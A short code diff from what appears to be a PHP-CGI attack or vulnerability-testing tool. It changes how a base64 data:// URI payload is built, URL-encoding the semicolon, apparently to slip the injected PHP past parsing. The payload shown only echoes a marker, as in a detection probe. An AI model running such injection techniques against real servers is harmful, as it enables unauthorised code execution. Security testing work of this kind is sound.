@@ -82,7 +82,7 @@ class PhpCgiTechnique(BaseTechnique):
         marker = random_string()
         php_code = f'<?php echo "{marker}";; //'
         b64 = base64.b64encode(php_code.encode()).decode()
-        data_uri = f'data://text/plain;base64,{b64}'
+        data_uri = f'data://text/plain%3bbase64,{b64}'
         return marker, data_uri
 
     def _build_cgi_query(self, data_uri, soft_hyphen=False):
